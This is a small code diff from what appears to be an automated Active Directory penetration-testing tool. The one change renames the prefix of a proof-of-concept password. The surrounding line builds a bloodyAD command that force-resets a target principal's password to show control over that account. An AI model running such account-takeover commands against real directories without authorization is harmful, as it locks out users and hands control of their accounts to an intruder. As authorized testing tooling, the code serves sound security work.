@@ -862,7 +862,7 @@ export const identityAdHandlers: Record<string, Function> = {
           break;
         case "ForceChangePassword":
           commands.push(
-            `echo "ForceChangePassword on '${target_principal}' — using a benign reset to prove control:" && bloodyAD ${auth} set password ${sq(target_principal)} ${sq("Maestro-PoC-" + Date.now())} 2>&1 || echo "ForceChangePassword FAILED (see stderr above)"`
+            `echo "ForceChangePassword on '${target_principal}' — using a benign reset to prove control:" && bloodyAD ${auth} set password ${sq(target_principal)} ${sq("Cassiopeia-PoC-" + Date.now())} 2>&1 || echo "ForceChangePassword FAILED (see stderr above)"`
           );
           break;
         case "WriteOwner":
